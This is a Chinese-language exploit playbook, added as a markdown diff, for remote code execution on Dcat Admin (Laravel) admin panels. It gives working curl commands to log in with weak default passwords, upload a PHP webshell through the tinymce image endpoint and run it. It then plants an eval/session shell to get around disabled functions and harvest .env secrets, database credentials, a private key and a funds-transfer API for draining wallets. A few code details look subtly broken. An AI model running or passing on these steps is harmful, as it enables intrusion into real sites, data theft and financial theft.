@@ -1,0 +1,60 @@
+# Dcat Admin tinymce 上传 → .php 执行 RCE（含 .env 收割）
+
+## 前置条件
+- 目标为 Dcat Admin（Laravel）后台，登录页 /admin/auth/login。
+- 有可用后台凭据：首选弱口令 admin/admin、admin/admin888 等（GET /admin/auth/login 取 _token → POST 同 URL）。
+- 站点由 PHP-FPM 解析，且 /uploads/... 目录下的 .php 会被执行（不是纯静态托管）。
+
+## 步骤
+
+### 1) 登录后台
+```bash
+BASE=http://TARGET:PORT
+J=$(mktemp); TOK=$(curl -s -c $J "$BASE/admin/auth/login" | grep -oP 'name="_token" value="\K[^"]+')
+curl -s -b $J -c $J -X POST "$BASE/admin/auth/login" \
+ --data "_token=$TOK&username=admin&password=admin"
+# 判据: {"status":true,"data":{"message":"登录成功 !"}} 且 cookie 更新
+```
+
+### 2) 取带 CSRF 的上传端点
+访问任意带 tinymce 编辑器的表单页（如 /admin/goods/create），从页面 JS/字段中提取 upload_url：
+```
+upload_url = $BASE/admin/dcat-api/tinymce/upload?_token=<TOKEN>&dir=tinymce/images
+```
+（TOKEN 即页面里 X-CSRF-TOKEN / _token，与登录 token 可能是同一个；直接把页面里的完整 upload_url 原样用即可。）
+
+### 3) 上传 .php（伪装图片 Content-Type）
+```bash
+printf '<?php echo "PWNED|".PHP_VERSION."|".getcwd; ?>' > s.php
+curl -s -b $J -H 'X-CSRF-TOKEN: '"$TOK" \
+ -F 'file=@s.php;type=image/jpeg;filename=s.php' \
+ "$BASE/admin/dcat-api/tinymce/upload?_token=$TOK&dir=tinymce/images"
+# 判据: {"location":"http://TARGET:PORT/uploads/tinymce/images/<hash>139.php"}
+```
+
+### 4) 验证执行
+```bash
+curl -s "$BASE/uploads/tinymce/images/<返回的hash>.php"
+# 判据: 输出 PWNED|7.4.33|/www/wwwroot/site/
+# = 文件被 PHP-FPM 执行（任意代码执行成立），并顺带泄露 web 绝对路径
+```
+
+### 5) 落交互马 + 收割 .env（disable_functions 全禁时用自定义马绕过）
+上传一个带 register_session/session_eval 的 eval 马，POST password=php 注册会话后 session_eval 执行命令：
+```bash
+# 读应用的 .env（路径取上一步泄露的 webroot 的上一级）
+session_eval: cat /www/wwwroot/site/
+```
+.env 常见高价值项：DB_HOST/DB_PORT/DB_DATABASE/DB_USERNAME/DB_PASSWORD（常为 root）、
+REDIS_HOST/PORT（常无密码）、OWNER_PRIVATE_KEY、RECEIVE_ADDRESS、TRANSFER_API（内部资金转账接口）。
+
+### 6) 后续纵深
+- 用 DB 凭据连库拖业务表（用户凭证、wallet_transactions / 资金流水）。
+- 用 OWNER_PRIVATE_KEY / TRANSFER_API 评估链上或内部转账接口的资金划转能力（属资金链路验证，需授权边界内做）。
+
+## 失败时的常见原因
+- 登录 200 但 status:false → 口令不对，换弱口令或从前端/源码找默认凭据。
+- 上传返回 422/{"status":false} → _token 过期或未带 X-CSRF-TOKEN；重新从页面取。
+- location 后缀被改成 .jpg/.png → 该实例有扩展名白名单（部分 Dcat 版本修复过），尝试 size/扩展名变形或改走其它接口。
+- GET 上传的 .php 返回源码原文 → 该目录不解析 PHP（静态托管/CDN），此路不通，转 XSS/越权读数据。
+- 执行报 502/500 → 马语法错误或 disable_functions 限制；用 eval+session 马规避直接函数禁用。
